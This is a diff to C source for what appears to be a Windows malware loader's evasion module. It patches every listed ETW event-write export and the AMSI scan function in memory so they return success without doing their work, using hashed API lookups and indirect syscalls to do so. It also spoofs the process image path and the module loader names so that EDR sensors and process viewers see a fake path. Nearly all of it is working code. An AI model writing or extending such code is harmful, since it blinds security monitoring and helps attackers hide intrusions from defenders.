@@ -40,21 +40,13 @@ DWORD g_EtwFailStep = 0;
  *    - No RWX: page flips RX → RW (write only), then RW → RX (restore execute).
      *      The page never holds execute + write simultaneously.
  * ============================================================ */
-BOOL Opsec_PatchEtw(void)
+/* Patch one ETW write export to:
+ *    33 C0    xor eax, eax    (return STATUS_SUCCESS / 0)
+ *    C3       ret
+ * Returns 1 patched, 0 not found, -1 protect/write failure. */
+static int PatchEtwOne(PBYTE pEtw, DWORD dwProtectSsn, PVOID pProtectTrampoline)
 {
-    g_EtwFailStep = 0;
-
-    HMODULE hNtdll = GetModuleHandleH(g_Hash_ntdll);
-    if (!hNtdll) { g_EtwFailStep = 1; return FALSE; }
-
-    PBYTE pEtw = (PBYTE)GetProcAddressH(hNtdll, g_Hash_EtwEventWrite);
-    if (!pEtw) { g_EtwFailStep = 2; return FALSE; }
-
-    DWORD dwProtectSsn       = 0;
-    PVOID pProtectTrampoline = NULL;
-    if (!Syscalls_GetParamsByHash(g_Hash_ZwProtectVirtualMemory,
-                                  &dwProtectSsn, &pProtectTrampoline))
-    { g_EtwFailStep = 3; return FALSE; }
+    if (!pEtw) return 0;
 
     pfnNtProtect_t pNtProtect = (pfnNtProtect_t)HellsHallSyscall;
 
@@ -62,26 +54,75 @@ BOOL Opsec_PatchEtw(void)
     SIZE_T regionSize = 8;
     ULONG  dwOldProtect = 0;
 
-	SetSyscallParams(dwProtectSsn, pProtectTrampoline);
+    SetSyscallParams(dwProtectSsn, pProtectTrampoline);
     NTSTATUS st = pNtProtect((HANDLE)-1, &pPage, &regionSize, PAGE_READWRITE, &dwOldProtect);
-    if (!NT_SUCCESS(st)) { g_EtwFailStep = 4; return FALSE; }
+    if (!NT_SUCCESS(st)) return -1;
 
-    /* 5. Write patch: xor eax,eax (33 C0) + ret (C3)
-     *    Overwrites the first 3 bytes of EtwEventWrite's prologue.
-     *    On x64 the prologue begins with  mov r10,rcx (4D 8B D1)  which is
-     *    4 bytes; our 3-byte patch replaces it entirely before any real work
-     *    is done.  RAX = 0 = STATUS_SUCCESS: callers see a clean return. */
     pEtw[0] = 0x33;   /* xor eax, eax */
     pEtw[1] = 0xC0;
     pEtw[2] = 0xC3;   /* ret          */
 
-    /* 6. Flip page back: RW → RX (close write window, restore execute bit) */
     pPage      = (PVOID)pEtw;
     regionSize = 8;
-	SetSyscallParams(dwProtectSsn, pProtectTrampoline);
-    pNtProtect((HANDLE)-1, &pPage, &regionSize, PAGE_EXECUTE_READ, &dwOldProtect);
+    SetSyscallParams(dwProtectSsn, pProtectTrampoline);
+    st = pNtProtect((HANDLE)-1, &pPage, &regionSize, PAGE_EXECUTE_READ, &dwOldProtect);
+    if (!NT_SUCCESS(st)) {
+        /* Retry once: leaving the page RW (non-executable) would fault the
+         * next call into this ntdll page. */
+        pPage      = (PVOID)pEtw;
+        regionSize = 8;
+        SetSyscallParams(dwProtectSsn, pProtectTrampoline);
+        st = pNtProtect((HANDLE)-1, &pPage, &regionSize, PAGE_EXECUTE_READ, &dwOldProtect);
+    }
+    if (!NT_SUCCESS(st)) {
+        g_OpsecDiag |= OPSEC_DIAG_ETW_RESTORE_FAIL;
+        return -1;
+    }
 
-    return TRUE;
+    return 1;
+}
+
+BOOL Opsec_PatchEtw(void)
+{
+    g_EtwFailStep = 0;
+
+    HMODULE hNtdll = GetModuleHandleH(g_Hash_ntdll);
+    if (!hNtdll) { g_EtwFailStep = 1; return FALSE; }
+
+    DWORD hashes[6] = {
+        g_Hash_EtwEventWrite,
+        g_Hash_EtwEventWriteEx,
+        g_Hash_EtwEventWriteFull,
+        g_Hash_EtwEventWriteString,
+        g_Hash_EtwEventWriteTransfer,
+        g_Hash_EtwEventWriteNoRegistration
+    };
+
+    DWORD dwProtectSsn       = 0;
+    PVOID pProtectTrampoline = NULL;
+    if (!Syscalls_GetParamsByHash(g_Hash_ZwProtectVirtualMemory,
+                                  &dwProtectSsn, &pProtectTrampoline))
+    { g_EtwFailStep = 3; return FALSE; }
+
+    BOOL primaryPatched = FALSE;
+
+    for (int i = 0; i < 6; i++) {
+        PBYTE pEtw = (PBYTE)GetProcAddressH(hNtdll, hashes[i]);
+        if (!pEtw) {
+            if (i == 0) { g_EtwFailStep = 2; return FALSE; }
+            continue;
+        }
+
+        int r = PatchEtwOne(pEtw, dwProtectSsn, pProtectTrampoline);
+        if (r < 0) {
+            if (i == 0) { g_EtwFailStep = 4; return FALSE; }
+            g_OpsecDiag |= OPSEC_DIAG_ETW_SECONDARY_FAIL;
+            continue;
+        }
+        if (i == 0) primaryPatched = TRUE;
+    }
+
+    return primaryPatched;
 }
 
 /* ============================================================
@@ -138,17 +179,51 @@ BOOL Opsec_PatchAmsi(void)
     pPage      = (PVOID)pScan;
     regionSize = 8;
     SetSyscallParams(dwProtectSsn, pProtectTrampoline);
-    pNtProtect((HANDLE)-1, &pPage, &regionSize, PAGE_EXECUTE_READ, &dwOldProtect);
+    st = pNtProtect((HANDLE)-1, &pPage, &regionSize, PAGE_EXECUTE_READ, &dwOldProtect);
+    if (!NT_SUCCESS(st)) {
+        pPage      = (PVOID)pScan;
+        regionSize = 8;
+        SetSyscallParams(dwProtectSsn, pProtectTrampoline);
+        st = pNtProtect((HANDLE)-1, &pPage, &regionSize, PAGE_EXECUTE_READ, &dwOldProtect);
+    }
+    if (!NT_SUCCESS(st)) {
+        g_OpsecDiag |= OPSEC_DIAG_AMSI_RESTORE_FAIL;
+        return FALSE;
+    }
 
     return TRUE;
+}
+
+/* Persistent backing for the LDR names. The loader's own UNICODE_STRING
+ * buffers are usually large enough, but a spoofed name can outgrow them;
+ * pointing at .data keeps the names valid for the process lifetime. */
+static WCHAR s_spoofFullPath[80];
+static WCHAR s_spoofBaseName[64];
+
+/* Replace a UNICODE_STRING in place when it fits; otherwise repoint it at
+ * the pre-filled fallback buffer. */
+static void SpoofUnicodeString(PUNICODE_STRING pDst, const WCHAR* src,
+                               WCHAR* fallback, USHORT fallbackChars) {
+    SIZE_T len = custom_wcslen(src);
+    USHORT bytes = (USHORT)(len * sizeof(WCHAR));
+
+    if (pDst->Buffer && pDst->MaximumLength >= bytes + sizeof(WCHAR)) {
+        custom_memset(pDst->Buffer, 0, pDst->MaximumLength);
+        custom_memcpy(pDst->Buffer, src, bytes);
+        pDst->Length = bytes;
+    } else {
+        pDst->Buffer        = fallback;
+        pDst->Length        = bytes;
+        pDst->MaximumLength = (USHORT)(fallbackChars * sizeof(WCHAR));
+    }
 }
 
 /* ============================================================
  *  Opsec_SpoofPeb
  *
- *  Modifies PEB->ProcessParameters->ImagePathName so that
- *  tools like Process Hacker show a fake path instead of the
- *  actual one.
+ *  Modifies PEB->ProcessParameters->ImagePathName and the main
+ *  module's LDR names so tools that enumerate modules (not just
+ *  the process parameters) also see the fake path.
  * ============================================================ */
 void Opsec_SpoofPeb(const wchar_t* fakePath) {
 #if defined(_M_X64)
@@ -175,6 +250,58 @@ void Opsec_SpoofPeb(const wchar_t* fakePath) {
         custom_memset(pParams->CommandLine.Buffer, 0, pParams->CommandLine.MaximumLength);
         custom_memcpy(pParams->CommandLine.Buffer, fakePath, byteLen);
         pParams->CommandLine.Length = byteLen;
+    }
+
+    /* --------------------------------------------------------
+     *  LDR names of the main module
+     *
+     *  ImagePathName/CommandLine are only one view. Module
+     *  enumerators (System Informer, EDR sensors, GetModuleFileNameW)
+     *  read LDR_DATA_TABLE_ENTRY.BaseDllName/FullDllName. The first
+     *  InMemoryOrder entry is the executable.
+     *
+     *  NOTE: Stub/Structs.h defines the entry as a view based at
+     *  InMemoryOrderLinks (offset 0), not at the real entry start —
+     *  FullDllName/BaseDllName offsets are relative to that link.
+     * -------------------------------------------------------- */
+    if (pPeb->Ldr &&
+        pPeb->Ldr->InMemoryOrderModuleList.Flink != &pPeb->Ldr->InMemoryOrderModuleList) {
+
+        PLIST_ENTRY pHead = &pPeb->Ldr->InMemoryOrderModuleList;
+        PLDR_DATA_TABLE_ENTRY pEntry = NULL;
+
+        for (PLIST_ENTRY pCur = pHead->Flink; pCur != pHead; pCur = pCur->Flink) {
+            PLDR_DATA_TABLE_ENTRY pCandidate = CONTAINING_RECORD(
+                pCur, LDR_DATA_TABLE_ENTRY, InMemoryOrderLinks);
+            if (pCandidate->DllBase == pPeb->Reserved3[1]) {
+                pEntry = pCandidate;
+                break;
+            }
+        }
+
+        /* Only fall back to the sole entry. Renaming an arbitrary first module
+         * (e.g. kernel32) would make later LoadLibrary calls load a second copy. */
+        if (!pEntry && pHead->Flink == pHead->Blink && pHead->Flink != pHead)
+            pEntry = CONTAINING_RECORD(pHead->Flink, LDR_DATA_TABLE_ENTRY, InMemoryOrderLinks);
+
+        if (pEntry) {
+            SIZE_T fullLen = custom_wcslen(fakePath);
+            if (fullLen >= 79) fullLen = 79;
+            custom_memset(s_spoofFullPath, 0, sizeof(s_spoofFullPath));
+            custom_memcpy(s_spoofFullPath, fakePath, fullLen * sizeof(WCHAR));
+
+            const WCHAR* pBaseName = fakePath;
+            for (const WCHAR* p = fakePath; *p; p++) {
+                if (*p == L'\\') pBaseName = p + 1;
+            }
+            SIZE_T baseLen = custom_wcslen(pBaseName);
+            if (baseLen >= 63) baseLen = 63;
+            custom_memset(s_spoofBaseName, 0, sizeof(s_spoofBaseName));
+            custom_memcpy(s_spoofBaseName, pBaseName, baseLen * sizeof(WCHAR));
+
+            SpoofUnicodeString(&pEntry->FullDllName, s_spoofFullPath, s_spoofFullPath, 80);
+            SpoofUnicodeString(&pEntry->BaseDllName, s_spoofBaseName, s_spoofBaseName, 64);
+        }
     }
 
     /* --------------------------------------------------------
